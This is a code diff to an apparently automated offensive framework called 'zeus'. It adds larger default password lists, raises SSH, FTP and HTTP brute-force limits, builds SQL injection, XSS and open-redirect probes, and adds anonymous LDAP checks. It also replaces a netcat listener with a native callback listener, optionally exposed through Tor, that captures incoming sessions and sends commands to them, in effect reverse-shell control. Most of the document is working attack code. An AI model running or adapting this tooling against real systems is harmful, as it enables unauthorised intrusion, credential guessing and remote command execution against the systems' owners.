@@ -484,14 +484,35 @@ log = logging.getLogger("zeus")
 def ensure_wordlists() -> None:
     global DEFAULT_WORDLIST
     WORDLISTS.mkdir(parents=True, exist_ok=True)
-    if not DEFAULT_USERS.exists():
-        DEFAULT_USERS.write_text(
-            "root\nadmin\nadministrator\nuser\ntest\nguest\noracle\npostgres\nubuntu\npi\n"
-            "svc_backup\ndeploy\njenkins\ngit\nansible\n")
-    if not DEFAULT_PASSES.exists():
-        DEFAULT_PASSES.write_text(
-            "root\nadmin\npassword\n123456\n12345678\nadmin123\nletmein\ntoor\nchangeme\n"
-            "qwerty\nwelcome\nP@ssw0rd\nPassword1\nSpring2025\nSummer2025!\n")
+    bundled = Path(__file__).resolve().parent / "wordlists"
+
+    def seed(target: Path, name: str, fallback: str) -> None:
+        if target.exists() and target.stat().st_size > 0:
+            return
+        template = bundled / name
+        try:
+            if template.is_file() and template.stat().st_size > 0:
+                target.write_text(template.read_text(encoding="utf-8"),
+                                  encoding="utf-8")
+                return
+        except OSError:
+            pass
+        target.write_text(fallback, encoding="utf-8")
+
+    seed(DEFAULT_USERS, "users.txt",
+         "root\nadmin\nadministrator\nuser\ntest\nguest\noracle\npostgres\n"
+         "ubuntu\npi\nsvc_backup\ndeploy\njenkins\ngit\nansible\nservice\n"
+         "developer\noperator\nbackup\nwww-data\n")
+    seed(DEFAULT_PASSES, "passes.txt",
+         "root\nadmin\npassword\n123456\n12345678\nadmin123\nletmein\ntoor\n"
+         "changeme\nqwerty\nwelcome\nP@ssw0rd\nPassword1\nSpring2025\n"
+         "Summer2025!\nPassw0rd!\nAdmin@123\nPassword123\nqwerty123\n"
+         "password1\n123456789\niloveyou\nprincess\nfootball\nmonkey\n")
+    seed(WORDLISTS / "small.txt", "small.txt",
+         "admin\nlogin\napi\nbackup\n.git\nconfig\nuploads\nphpmyadmin\n"
+         "server-status\n.env\nconsole\nactuator\nswagger\napi-docs\n"
+         "health\nmetrics\nadminer\nwp-admin\nwp-login.php\nphpinfo.php\n"
+         ".git/HEAD\n.env.bak\nconfig.json\nrobots.txt\n")
     if not DEFAULT_WORDLIST.exists():
         # Kali ships rockyou.txt.gz - extract it once into the repo wordlists dir.
         gz = Path("/usr/share/wordlists/rockyou.txt.gz")
@@ -1495,15 +1516,109 @@ class Listener:
     """
     TORRC = Path("/etc/tor/torrc")
 
-    def __init__(self, mode: str, wg: WireGuard, bus: "Bus", lport: int | None = None):
+    def __init__(self, mode: str, wg: WireGuard, bus: "Bus", lport: int | None = None,
+                 bind_host: str = ""):
         self.mode = mode
         self.wg = wg
         self.bus = bus
+        self.bind_host = (bind_host or "").strip()
         self.port = lport or rand_port()
         self.host = ""
         self.info = ""
         self.proc: subprocess.Popen | None = None
         self.hs_dir = ROOT / "onion"
+        # Native Python listener state. The old implementation only started
+        # ``nc`` when available and otherwise reported success while listening
+        # on nothing; this binds a real socket on every platform.
+        self._sock: socket.socket | None = None
+        self._thread: threading.Thread | None = None
+        self._stop = threading.Event()
+        self._lock = threading.Lock()
+        self._sessions: dict[str, dict[str, Any]] = {}
+        self._session_seq = 0
+
+    # ---- native listener ------------------------------------------------
+    def _accept_loop(self) -> None:
+        while not self._stop.is_set():
+            sock = self._sock
+            if sock is None:
+                break
+            try:
+                conn, addr = sock.accept()
+            except socket.timeout:
+                continue
+            except OSError:
+                break
+            peer = (f"{addr[0]}:{addr[1]}" if isinstance(addr, tuple)
+                    else str(addr))
+            with self._lock:
+                self._session_seq += 1
+                sid = f"S{self._session_seq}"
+                self._sessions[sid] = {
+                    "id": sid, "peer": peer, "at": now_iso(),
+                    "conn": conn, "bytes": 0, "buffer": bytearray(),
+                }
+            self.bus.emit("listener", {"event": "connected", "id": sid,
+                                       "peer": peer})
+            threading.Thread(target=self._drain, args=(sid, conn),
+                             name=f"zeus-listener-{sid}", daemon=True).start()
+
+    def _drain(self, sid: str, conn: socket.socket) -> None:
+        """Capture callback data without blocking the accept loop."""
+        try:
+            conn.settimeout(0.5)
+            while not self._stop.is_set():
+                try:
+                    chunk = conn.recv(4096)
+                except socket.timeout:
+                    continue
+                except OSError:
+                    break
+                if not chunk:
+                    break
+                with self._lock:
+                    session = self._sessions.get(sid)
+                    if session is None:
+                        break
+                    if len(session["buffer"]) < 1_048_576:
+                        session["buffer"].extend(chunk)
+                    session["bytes"] = session.get("bytes", 0) + len(chunk)
+                self.bus.emit("listener", {
+                    "event": "data", "id": sid,
+                    "peer": (session or {}).get("peer", ""),
+                    "preview": chunk.decode("utf-8", "replace")[:512],
+                    "bytes": len(chunk)})
+        finally:
+            with self._lock:
+                session = self._sessions.get(sid)
+                peer = (session or {}).get("peer", "")
+            self.bus.emit("listener", {"event": "closed", "id": sid,
+                                       "peer": peer})
+
+    def session_list(self) -> list[dict[str, Any]]:
+        with self._lock:
+            return [{k: v for k, v in session.items()
+                     if k not in ("conn", "buffer")}
+                    for session in self._sessions.values()]
+
+    def received(self, session_id: str) -> str:
+        with self._lock:
+            session = self._sessions.get(session_id)
+            return (bytes(session["buffer"]).decode("utf-8", "replace")
+                    if session else "")
+
+    def send(self, session_id: str, data: str) -> bool:
+        """Send a command to a captured callback session."""
+        with self._lock:
+            session = self._sessions.get(session_id)
+            conn = (session or {}).get("conn")
+        if conn is None:
+            return False
+        try:
+            conn.sendall((data + ("" if data.endswith("\n") else "\n")).encode("utf-8"))
+            return True
+        except OSError:
+            return False
 
     def _start_tunnel(self) -> tuple[bool, str]:
         if self.mode == "wg":
@@ -1530,25 +1645,60 @@ class Listener:
                     return True, f"hidden service {self.host}:{self.port}"
                 time.sleep(0.5)
             return False, "tor did not publish hidden service"
-        self.host = local_ip()
+        self.host = self.bind_host or local_ip()
         return True, f"direct {self.host}:{self.port}"
 
     def start(self) -> tuple[bool, str]:
         ok, msg = self._start_tunnel()
         if not ok:
+            self.bus.emit("security", f"listener failed: {msg}")
             return False, msg
         bind = "127.0.0.1" if self.mode == "onion" else self.host
-        argv = ["nc", "-lvp", str(self.port), "-s", bind] if have("nc") else []
-        if argv:
-            try:
-                self.proc = subprocess.Popen(argv, stdout=subprocess.DEVNULL,
-                                             stderr=subprocess.DEVNULL)
-            except Exception as e:
-                return False, f"nc failed: {e}"
-        self.bus.emit("security", f"listener up {msg}")
-        return True, msg
+        family = socket.AF_INET6 if ":" in bind else socket.AF_INET
+        sock = socket.socket(family, socket.SOCK_STREAM)
+        try:
+            exclusive = getattr(socket, "SO_EXCLUSIVEADDRUSE", None)
+            if exclusive is not None:
+                # Windows SO_REUSEADDR would let another process share the port;
+                # exclusive binding makes a conflict fail loudly instead.
+                sock.setsockopt(socket.SOL_SOCKET, exclusive, 1)
+            else:
+                sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+            sock.bind((bind, int(self.port)))
+            sock.listen(8)
+            sock.settimeout(0.5)
+        except OSError as exc:
+            sock.close()
+            failure = f"cannot bind listener {bind}:{self.port}: {exc}"
+            self.bus.emit("security", f"listener failed: {failure}")
+            return False, failure
+        self.port = int(sock.getsockname()[1])
+        self._stop.clear()
+        self._sock = sock
+        self.info = f"{bind}:{self.port}"
+        self._thread = threading.Thread(target=self._accept_loop,
+                                        name="zeus-listener", daemon=True)
+        self._thread.start()
+        self.bus.emit("security", f"listener up {bind}:{self.port}")
+        return True, f"listening on {bind}:{self.port}"
 
     def stop(self) -> None:
+        self._stop.set()
+        sock, self._sock = self._sock, None
+        if sock is not None:
+            try:
+                sock.close()
+            except OSError:
+                pass
+        with self._lock:
+            sessions = list(self._sessions.values())
+        for session in sessions:
+            conn = session.get("conn")
+            if conn is not None:
+                try:
+                    conn.close()
+                except OSError:
+                    pass
         if self.proc and self.proc.poll() is None:
             self.proc.terminate()
         self.bus.emit("security", "listener down")
@@ -1557,8 +1707,11 @@ class Listener:
         """Write payloads into a random staging dir, return the base path."""
         d = PAYLOADS / secrets.token_hex(4)
         d.mkdir(parents=True, exist_ok=True)
-        for k, v in pf.all().items():
-            atomic_write(d / f"{secrets.token_hex(3)}.sh", v + "\n")
+        try:
+            pf.write_all(stage=d)
+        except Exception:
+            shutil.rmtree(d, ignore_errors=True)
+            raise
         return str(d)
 
 
@@ -2074,6 +2227,10 @@ RULES: list[Technique] = [
     Technique("HTTP fingerprint", ("http", "https", "http-alt", "http-proxy", "ssl/http"),
               "command", "T1595.002", "enumerate", 0.50,
               "Stack, CMS and version before injection.", ["whatweb", "-a", "3", "{url}"]),
+    Technique("HTTP active input review", ("http", "https", "http-alt", "http-proxy", "ssl/http"),
+              "command", "T1190", "exploit", 0.56,
+              "Header, CORS, cookie, error-disclosure, reflection and redirect checks.",
+              ["zeus-web-surface", "-u", "{url}"]),
     Technique("Web content discovery", ("http", "https", "http-alt", "ssl/http"), "custom",
               "T1595.003", "enumerate", 0.60, "Forces hidden paths, panels, backups."),
     Technique("SQL injection sweep", ("http", "https", "http-alt", "ssl/http"), "sqlmap",
@@ -2379,10 +2536,11 @@ VERDICTS = {
     "ftp": (r"Anonymous FTP login allowed|ftp-anon:.+allowed", 0.85),
     "smb": (r"Sharename|Disk\s+IPC", 0.70),
     "msrpc": (r"user:\[|Sharename|Domain Name|Password Policy|SID", 0.65),
-    "ldap": (r"namingContexts|dn:", 0.65),
+    "ldap": (r"namingContexts|dn:|ldap-anon:\s*allowed|Anonymous LDAP bind succeeded", 0.65),
     "tls": (r"TLSv1\.[23]|subject=", 0.55),
     "http": (r"\[(?:200 OK|30[0-9]|40[0-9]|50[0-9])[^\]]*\]|^\s*Server:|"
              r"X-Powered-By|Status:\s*(?:200|30[0-9]|401|403)", 0.55),
+    "content": (r"^/\S.*\[\d{3}\b", 0.55),
 }
 CRED_RE = re.compile(
     r"\[(\d+)\]\[([a-z0-9-]+)\]\s+host:\s*(\S+)[^\n]*?"
@@ -2921,42 +3079,69 @@ SQL_ERRORS = re.compile(
 UA = "Mozilla/5.0 (X11; Linux x86_64) ZEUS/9.3"
 
 
-def _fetch(url: str, timeout: float = 6.0, method: str = "GET", data: bytes | None = None,
-           headers: dict | None = None) -> tuple[int, str, str]:
-    """Return (status, reason, text). TLS verification is off (lab targets)."""
+def _fetch_full(url: str, timeout: float = 6.0, method: str = "GET",
+                data: bytes | None = None, headers: dict | None = None,
+                follow_redirects: bool = True
+                ) -> tuple[int, str, dict[str, str], list[str], str]:
+    """Return (status, reason, headers, set-cookies, text). TLS verify is off."""
     import urllib.error
     ctx = ssl._create_unverified_context()
     hdrs = {"User-Agent": UA, "Accept": "*/*"}
     if headers:
         hdrs.update(headers)
     req = urllib.request.Request(url, data=data, headers=hdrs, method=method)
+
+    class _NoRedirect(urllib.request.HTTPRedirectHandler):
+        def redirect_request(self, req, fp, code, msg, headers, newurl):
+            return None
+
+    handlers = [urllib.request.HTTPSHandler(context=ctx)]
+    if not follow_redirects:
+        handlers.append(_NoRedirect())
+    opener = urllib.request.build_opener(*handlers)
     try:
-        with urllib.request.urlopen(req, timeout=timeout, context=ctx) as r:
+        with opener.open(req, timeout=timeout) as r:
             body = r.read(200_000).decode("utf-8", "replace")
-            return r.status, getattr(r, "reason", "OK"), body
+            h = dict(r.headers.items())
+            cookies = r.headers.get_all("Set-Cookie") or []
+            return r.status, getattr(r, "reason", "OK"), h, cookies, body
     except urllib.error.HTTPError as e:
         try:
             body = e.read(200_000).decode("utf-8", "replace")
         except Exception:
             body = ""
-        return e.code, str(e.reason), body
+        h = dict(e.headers.items()) if e.headers else {}
+        cookies = e.headers.get_all("Set-Cookie") or [] if e.headers else []
+        return e.code, str(e.reason), h, cookies, body
+
+
+def _fetch(url: str, timeout: float = 6.0, method: str = "GET", data: bytes | None = None,
+           headers: dict | None = None) -> tuple[int, str, str]:
+    """Return (status, reason, text). TLS verification is off (lab targets)."""
+    status, reason, _headers, _cookies, body = _fetch_full(
+        url, timeout, method=method, data=data, headers=headers)
+    return status, reason, body
 
 
 def http_probe(url: str, timeout: float = 6.0) -> str:
-    """whatweb/curl replacement: status, headers, title, robots.txt."""
+    """whatweb/curl replacement: real headers, title, CMS hints, robots.txt."""
     lines: list[str] = []
     try:
-        status, reason, body = _fetch(url, timeout)
+        status, reason, response_headers, _cookies, body = _fetch_full(url, timeout)
         lines.append(f"[{status} {reason}] URL: {url}")
         m = re.search(r"<title[^>]*>(.*?)</title>", body, re.I | re.S)
         if m:
             lines.append("Title: " + re.sub(r"\s+", " ", m.group(1)).strip()[:160])
-        for pat, label in ((r"Server:\s*([^\r\n]+)", "Server"),
-                           (r"X-Powered-By:\s*([^\r\n]+)", "X-Powered-By"),
-                           (r"Set-Cookie:\s*([^\r\n;]+)", "Set-Cookie")):
-            mm = re.search(pat, body, re.I)
+        normalized = {str(k).lower(): str(v) for k, v in response_headers.items()}
+        for header, label in (("server", "Server"),
+                              ("x-powered-by", "X-Powered-By"),
+                              ("set-cookie", "Set-Cookie")):
+            if normalized.get(header):
+                lines.append(f"{label}: {normalized[header].strip()[:160]}")
+        if not any(line.startswith("Server:") for line in lines):
+            mm = re.search(r"Server:\s*([^\r\n]+)", body, re.I)
             if mm:
-                lines.append(f"{label}: {mm.group(1).strip()[:120]}")
+                lines.append(f"Server: {mm.group(1).strip()[:120]}")
         if re.search(r"wp-content|wp-includes", body, re.I):
             lines.append("CMS: WordPress")
         if re.search(r"csrfmiddlewaretoken|__viewstate|django", body, re.I):
@@ -2972,6 +3157,148 @@ def http_probe(url: str, timeout: float = 6.0) -> str:
     except Exception as e:
         lines.append(f"probe failed: {e}")
     return "\n".join(lines) or "no HTTP response"
+
+
+def web_surface_probe(url: str, timeout: float = 6.0) -> str:
+    """Header, cookie, CORS, error-disclosure and input-reflection review."""
+    from urllib.parse import parse_qs, urlencode
+    lines: list[str] = []
+    try:
+        status, reason, raw_headers, cookies, body = _fetch_full(url, timeout)
+    except Exception as e:
+        return f"probe failed: {e}"
+    headers = {str(k).lower(): str(v) for k, v in raw_headers.items()}
+    lines.append(f"[{status} {reason}] URL: {url}")
+    for header, label in (("server", "Server"), ("x-powered-by", "X-Powered-By"),
+                          ("access-control-allow-origin", "CORS allow-origin"),
+                          ("location", "Location")):
+        if headers.get(header):
+            lines.append(f"{label}: {headers[header][:200]}")
+    title = re.search(r"<title[^>]*>(.*?)</title>", body, re.I | re.S)
+    if title:
+        lines.append("Title: " + re.sub(r"\s+", " ", title.group(1)).strip()[:160])
+    required = ["content-security-policy", "x-content-type-options",
+                "x-frame-options", "referrer-policy"]
+    if url.lower().startswith("https://"):
+        required.append("strict-transport-security")
+    missing = [name for name in required if name not in headers]
+    if missing:
+        lines.append("Missing security headers: " + ", ".join(missing))
+    if headers.get("access-control-allow-origin") == "*":
+        lines.append("CORS: wildcard allow-origin (any site can read responses)")
+    cookie_problems: list[str] = []
+    for cookie in cookies or ([headers["set-cookie"]] if headers.get("set-cookie") else []):
+        first = str(cookie).split(";", 1)[0]
+        cname = first.split("=", 1)[0].strip() or "cookie"
+        low = str(cookie).lower()
+        absent = [flag for flag in ("httponly", "samesite")
+                  if flag not in low]
+        if url.lower().startswith("https://") and "secure" not in low:
+            absent.append("secure")
+        if absent:
+            cookie_problems.append(f"{cname} missing {', '.join(absent)}")
+    if cookie_problems:
+        lines.append("Cookie flags: " + "; ".join(cookie_problems[:5]))
+    error_match = re.search(
+        r"traceback \(most recent call last\)|you have an error in your sql syntax|"
+        r"ORA-\d{5}|fatal error:|uncaught exception|System\.NullReferenceException",
+        body, re.I)
+    if error_match:
+        lines.append(f"Error disclosure signature: {error_match.group(0)[:100]}")
+    try:
+        opt_status, _oreason, opt_headers, _ocookies, _obody = _fetch_full(
+            url, min(timeout, 4.0), method="OPTIONS")
+        allowed = {str(k).lower(): str(v) for k, v in opt_headers.items()}.get("allow", "")
+        lines.append(f"OPTIONS status: {opt_status}" + (f" Allow: {allowed}" if allowed else ""))
+    except Exception:
+        pass
+    # Reflection and off-host redirect checks for existing query parameters.
+    parsed = urlparse(url)
+    query = parse_qs(parsed.query, keep_blank_values=True)
+    for name in list(query)[:5]:
+        original = query[name][0] if query[name] else "1"
+        marker = original + 'zeus"><zeusXSS'
+        mutated = dict(query)
+        mutated[name] = [marker]
+        test_url = parsed._replace(query=urlencode(mutated, doseq=True)).geturl()
+        try:
+            m_status, _mr, m_headers, _mc, m_body = _fetch_full(test_url, timeout)
+        except Exception:
+            continue
+        if "<zeusXSS" in m_body and ("html" in str(
+                {str(k).lower(): v for k, v in m_headers.items()}.get("content-type", "")
+                ).lower() or "<html" in m_body.lower()):
+            lines.append(f"Parameter: {name} (GET) is vulnerable: unescaped HTML "
+                         "marker reflected (possible XSS - verify manually)")
+        redir_url = parsed._replace(query=urlencode(
+            {**{k: (v[0] if v else "") for k, v in query.items()},
+             name: "https://example.invalid/zeus-redirect"}, doseq=True)).geturl()
+        try:
+            r_status, _rr, r_headers, _rc, _rb = _fetch_full(
+                redir_url, timeout, follow_redirects=False)
+            location = {str(k).lower(): str(v)
+                        for k, v in r_headers.items()}.get("location", "")
+            if 300 <= r_status < 400 and "example.invalid" in location:
+                lines.append(f"Parameter: {name} (GET) is vulnerable: off-host redirect "
+                             f"to {location[:160]}")
+        except Exception:
+            pass
+    return "\n".join(lines) or "no HTTP response"
+
+
+def dig_lookup(host: str, reverse: bool = False, timeout: float = 5.0) -> str:
+    """Stdlib DNS resolution used when the ``dig`` binary is absent."""
+    host = (host or "").strip("[]")
+    if not host:
+        return "dig fallback: no host"
+    if reverse:
+        try:
+            name, aliases, _addresses = socket.gethostbyaddr(host)
+            return "\n".join([name, *aliases])
+        except (OSError, UnicodeError) as exc:
+            return f"dig fallback reverse lookup failed: {exc}"
+    addresses: list[str] = []
+    try:
+        for info in socket.getaddrinfo(host, None):
+            address = str(info[4][0])
+            if address not in addresses:
+                addresses.append(address)
+    except (OSError, UnicodeError) as exc:
+        return f"dig fallback lookup failed: {exc}"
+    return "\n".join(addresses) or f"no addresses for {host}"
+
+
+def _whois_query(server: str, query: str, timeout: float = 8.0) -> str:
+    with socket.create_connection((server, 43), timeout=timeout) as sock:
+        sock.settimeout(timeout)
+        sock.sendall((query + "\r\n").encode("utf-8", "replace"))
+        chunks: list[bytes] = []
+        total = 0
+        while total < 200_000:
+            data = sock.recv(4096)
+            if not data:
+                break
+            chunks.append(data)
+            total += len(data)
+    return b"".join(chunks).decode("utf-8", "replace")
+
+
+def whois_lookup(host: str, timeout: float = 8.0) -> str:
+    """Stdlib WHOIS lookup used when the ``whois`` binary is absent."""
+    query = (host or "").strip()
+    if not query:
+        return "whois fallback: no host"
+    try:
+        first = _whois_query("whois.iana.org", query, timeout)
+    except OSError as exc:
+        return f"whois fallback failed: {exc}"
+    referral = re.search(r"^refer:\s*(\S+)", first, re.I | re.M)
+    if referral:
+        try:
+            return _whois_query(referral.group(1), query, timeout)[:20000]
+        except OSError:
+            return first[:20000]
+    return first[:20000]
 
 
 def content_scan(origin: str, wordlist: Path, limit: int = 60, timeout: float = 3.0) -> str:
@@ -3005,32 +3332,81 @@ def content_scan(origin: str, wordlist: Path, limit: int = 60, timeout: float = 
     return "\n".join(found) if found else "no hidden paths found"
 
 
-def sqli_probe(url: str, timeout: float = 6.0) -> str:
-    """sqlmap replacement: single-quote error/boolean SQL injection test."""
+def sqli_probe(url: str, timeout: float = 6.0, data: str = "") -> str:
+    """sqlmap replacement: error/boolean SQL injection probes for GET or POST."""
     from urllib.parse import parse_qs, urlencode
     p = urlparse(url)
-    params = parse_qs(p.query, keep_blank_values=True)
-    names = list(params) or ["id"]
+    query_params = parse_qs(p.query, keep_blank_values=True)
+    body_params = parse_qs(data, keep_blank_values=True) if data else {}
+    names = list(body_params) or list(query_params) or ["id"]
+
+    def request_for(name: str, value: str) -> tuple[int, str]:
+        if body_params:
+            q = dict(body_params)
+            q[name] = [value]
+            payload = urlencode(q, doseq=True).encode()
+            st, _reason, body = _fetch(
+                url, timeout, method="POST", data=payload,
+                headers={"Content-Type": "application/x-www-form-urlencoded"})
+            return st, body
+        q = dict(query_params)
+        if name in query_params:
+            q[name] = [value]
+        else:
+            q[name] = [value]
+        test_url = p._replace(query=urlencode(q, doseq=True)).geturl()
+        st, _reason, body = _fetch(test_url, timeout)
+        return st, body
+
+    try:
+        baseline_status, baseline_body = request_for(
+            names[0], (body_params or query_params).get(names[0], ["1"])[0])
+    except Exception as exc:
+        return f"probe error: {exc}"
     out: list[str] = []
     for name in names:
-        q = dict(params)
-        q[name] = [(params[name][0] if name in params else "1") + "'"]
-        test_url = p._replace(query=urlencode(q, doseq=True)).geturl()
-        try:
-            st, _r, body = _fetch(test_url, timeout)
-            st0, _r0, body0 = _fetch(url, timeout)
-        except Exception as e:
-            out.append(f"probe error: {e}")
+        original = (body_params.get(name) or query_params.get(name) or ["1"])[0]
+        kind = "POST" if body_params else "GET"
+        payloads = [
+            (original + "'", "quote"),
+            (original + '"', "double-quote"),
+            ("' OR '1'='1", "boolean-true"),
+            ("' AND '1'='2", "boolean-false"),
+        ]
+        error_hit = ""
+        statuses: list[int] = []
+        lengths: list[int] = []
+        for payload, label in payloads:
+            try:
+                st, body = request_for(name, payload)
+            except Exception as exc:
+                out.append(f"probe error ({name}, {label}): {exc}")
+                continue
+            statuses.append(st)
+            lengths.append(len(body))
+            match = SQL_ERRORS.search(body)
+            if match:
+                error_hit = f"{match.group(0)} [payload: {payload}]"
+                out.append(f"Parameter: {name} ({kind}) is vulnerable: {error_hit}")
+                out.append(f"Type: error-based ({label}) · status {st}")
+                break
+        if error_hit:
             continue
-        m = SQL_ERRORS.search(body)
-        if m:
-            out.append(f"Parameter: {name} (GET) is vulnerable: {m.group(0)}")
-            out.append(f"Payload: {q[name][0]} · status {st}")
-        elif abs(len(body) - len(body0)) > 25 and st == 200:
-            out.append(f"Parameter: {name} (GET) differs by {len(body) - len(body0)}b "
+        base_len = len(baseline_body)
+        quote_len = lengths[0] if lengths else base_len
+        diff = quote_len - base_len
+        if statuses and statuses[0] == 200 and abs(diff) > 25:
+            out.append(f"Parameter: {name} ({kind}) differs by {diff}b on quote "
                        "(possible injection - verify manually)")
+        elif (len(lengths) >= 4 and statuses[0] == statuses[2] == 200
+              and abs(lengths[2] - base_len) > 25
+              and abs(lengths[3] - base_len) <= 25):
+            out.append(f"Parameter: {name} ({kind}) boolean differential observed "
+                       "(true/false differ; verify manually)")
         else:
-            out.append(f"Parameter: {name} not injectable (status {st0}/{st})")
+            first_status = statuses[0] if statuses else baseline_status
+            out.append(f"Parameter: {name} ({kind}) not injectable "
+                       f"(status {baseline_status}/{first_status})")
     return "\n".join(out) or "no parameters tested"
 
 
@@ -3057,7 +3433,7 @@ def ftp_anon(host: str, port: int, timeout: float = 4.0) -> str:
 
 
 def ssh_cred_brute(host: str, port: int, users: Path, passes: Path,
-                   timeout: float = 4.0, max_tries: int = 60,
+                   timeout: float = 4.0, max_tries: int = 200,
                    single_user: str = "", single_pass: str = "") -> str:
     """Hydra SSH replacement via OpenSSH + batched SSH_ASKPASS.
 
@@ -3070,12 +3446,12 @@ def ssh_cred_brute(host: str, port: int, users: Path, passes: Path,
         return ""
     try:
         u_list = [u.strip() for u in Path(users).read_text(encoding="utf-8").splitlines()
-                  if u.strip()][:20]
+                  if u.strip()][:100]
     except Exception:
         u_list = ["root", "admin", "user"]
     try:
         p_list = [p.strip() for p in Path(passes).read_text(encoding="utf-8").splitlines()
-                  if p.strip()][:20]
+                  if p.strip()][:300]
     except Exception:
         p_list = ["root", "admin", "password"]
     if single_user:
@@ -3177,17 +3553,17 @@ def ssh_cred_brute(host: str, port: int, users: Path, passes: Path,
 
 
 def cred_brute(host: str, port: int, service: str, users: Path, passes: Path,
-               timeout: float = 3.0, max_tries: int = 40,
+               timeout: float = 3.0, max_tries: int = 200,
                single_user: str = "", single_pass: str = "") -> str:
     """hydra replacement for ftp/http basic-auth using stdlib only."""
     try:
         u_list = [u.strip() for u in Path(users).read_text(encoding="utf-8").splitlines()
-                  if u.strip()][:20]
+                  if u.strip()][:100]
     except Exception:
         u_list = ["admin", "root", "user"]
     try:
         p_list = [p.strip() for p in Path(passes).read_text(encoding="utf-8").splitlines()
-                  if p.strip()][:20]
+                  if p.strip()][:300]
     except Exception:
         p_list = ["admin", "password", "root", "toor", "123456"]
     if single_user:
@@ -3272,6 +3648,113 @@ def py_scan_ports(host: str, limit: int = 120, timeout: float = 0.35) -> list[di
     return findings
 
 
+def nc_probe(host: str, port: int, timeout: float = 3.0,
+             data: bytes = b"") -> str:
+    """Minimal netcat replacement: connect, optionally send, read banner."""
+    try:
+        with socket.create_connection((host, port), timeout=timeout) as sock:
+            sock.settimeout(min(2.0, timeout))
+            banner = ""
+            if data:
+                sock.sendall(data)
+            try:
+                raw = sock.recv(2048)
+                banner = raw.decode("utf-8", "replace").strip()
+            except socket.timeout:
+                banner = ""
+        line = f"Connection to {host} {port} port [tcp/*] succeeded!"
+        return line + (f"\n{banner[:1024]}" if banner else "")
+    except OSError as exc:
+        return f"nc: connect to {host} port {port} failed: {exc}"
+
+
+def tcp_banner(host: str, port: int, timeout: float = 2.0,
+               probe: bytes = b"") -> str:
+    """Return only the service banner (first line of response), or ''."""
+    try:
+        with socket.create_connection((host, port), timeout=timeout) as sock:
+            sock.settimeout(min(2.0, timeout))
+            if probe:
+                sock.sendall(probe)
+            raw = sock.recv(2048)
+        text = raw.decode("utf-8", "replace").strip()
+        return text.splitlines()[0][:400] if text else ""
+    except OSError:
+        return ""
+
+
+def _ber_len(length: int) -> bytes:
+    if length < 128:
+        return bytes([length])
+    raw = length.to_bytes((length.bit_length() + 7) // 8, "big")
+    return bytes([0x80 | len(raw)]) + raw
+
+
+def _ber(tag: int, content: bytes) -> bytes:
+    return bytes([tag]) + _ber_len(len(content)) + content
+
+
+def _ber_int(value: int) -> bytes:
+    if value == 0:
+        raw = b"\x00"
+    else:
+        raw = value.to_bytes((value.bit_length() + 7) // 8, "big")
+        if raw[0] & 0x80:
+            raw = b"\x00" + raw
+    return _ber(0x02, raw)
+
+
+def ldap_anon(host: str, port: int = 389, timeout: float = 4.0) -> str:
+    """Minimal anonymous LDAP bind + rootDSE query (ldapsearch stand-in)."""
+    bind = _ber(0x30, _ber_int(1) + _ber(
+        0x60, _ber_int(3) + _ber(0x04, b"") + _ber(0x80, b"")))
+    attrs = _ber(0x30, b"".join(
+        _ber(0x04, name.encode())
+        for name in ("namingContexts", "defaultNamingContext",
+                     "supportedLDAPVersion", "supportedExtension")))
+    search = _ber(0x30, _ber_int(2) + _ber(
+        0x63, _ber(0x04, b"") + _ber(0x0a, b"\x00") + _ber(0x0a, b"\x00")
+        + _ber_int(0) + _ber_int(0) + _ber(0x01, b"\x00")
+        + _ber(0x87, b"objectClass") + attrs))
+    try:
+        with socket.create_connection((host, port), timeout=timeout) as sock:
+            sock.settimeout(timeout)
+            sock.sendall(bind)
+            reply = sock.recv(4096)
+            if not reply:
+                return "ldap-anon: no response to anonymous bind"
+            match = re.search(rb"\x61.{1,4}?\x0a\x01(.)", reply, re.S)
+            if match and match.group(1) != b"\x00":
+                return f"ldap-anon: anonymous bind rejected (resultCode {match.group(1)[0]})"
+            if not match and b"\x61" not in reply:
+                return "ldap-anon: unexpected bind response"
+            sock.sendall(search)
+            chunks: list[bytes] = []
+            sock.settimeout(1.0)
+            while True:
+                try:
+                    chunk = sock.recv(4096)
+                except socket.timeout:
+                    break
+                if not chunk:
+                    break
+                chunks.append(chunk)
+                if sum(len(c) for c in chunks) > 65536:
+                    break
+        data = b"".join(chunks)
+        readable = [m.decode("ascii", "replace") for m in
+                    re.findall(rb"[ -~]{4,}", data)]
+        useful = [line for line in readable
+                  if any(token in line.lower() for token in
+                         ("dc=", "namingcontexts", "supportedldapversion", "oid"))]
+        if useful:
+            return ("Anonymous LDAP bind succeeded\nldap-anon: allowed\n"
+                    + "\n".join(useful[:20]))
+        return "Anonymous LDAP bind succeeded\nldap-anon: allowed (no rootDSE attributes returned)"
+    except OSError as exc:
+        return f"ldap-anon error: {exc}"
+
+
 def py_smb_probe(host: str, port: int = 445, timeout: float = 3.0) -> str:
     """Minimal SMB1 negotiate probe (smbclient/enum4linux stand-in)."""
     dialects = b"\x02NT LM 0.12\x00\x02SMB 2.002\x00\x02SMB 2.???\x00"
@@ -3352,6 +3835,21 @@ class Executor:
             self.limiter.take()
             self._count()
             try:
+                isolation = getattr(self, "isolation_runner", None)
+                if callable(isolation):
+                    outcome = isolation(
+                        list(argv), max(5, int(task.timeout * self.scale)), env)
+                    if outcome.get("timed_out"):
+                        raise subprocess.TimeoutExpired(
+                            argv, max(5, int(task.timeout * self.scale)))
+                    if outcome.get("error"):
+                        raise RuntimeError(str(outcome["error"]))
+                    out = ((outcome.get("stdout") or "") +
+                           (outcome.get("stderr") or "")).strip()
+                    res.output = truncate(out)
+                    res.status, res.confidence = self._verdict(
+                        task, out, int(outcome.get("returncode") or 0))
+                    break
                 proc = subprocess.run(argv, capture_output=True, text=True,
                                       timeout=max(5, int(task.timeout * self.scale)),
                                       errors="replace", env=env)
@@ -3403,6 +3901,43 @@ class Executor:
             except Exception:
                 return default
 
+        if tool == "dig":
+            target = argv[-1] if len(argv) > 1 else ""
+            if not target:
+                return None
+            return dig_lookup(target, reverse="-x" in argv)
+        if tool == "whois":
+            target = argv[-1] if len(argv) > 1 else ""
+            if not target:
+                return None
+            return whois_lookup(target)
+        if tool in ("nc", "ncat", "netcat"):
+            positional = [a for a in argv[1:] if not a.startswith("-")]
+            if len(positional) < 2:
+                return None
+            try:
+                port = int(positional[1])
+            except ValueError:
+                return None
+            return nc_probe(positional[0], port)
+        if tool == "enum4linux":
+            target = next((a for a in argv[1:] if not a.startswith("-")), "")
+            return py_smb_probe(target) if target else None
+        if tool == "ldapsearch":
+            raw = opt("-H") or opt("-h") or ""
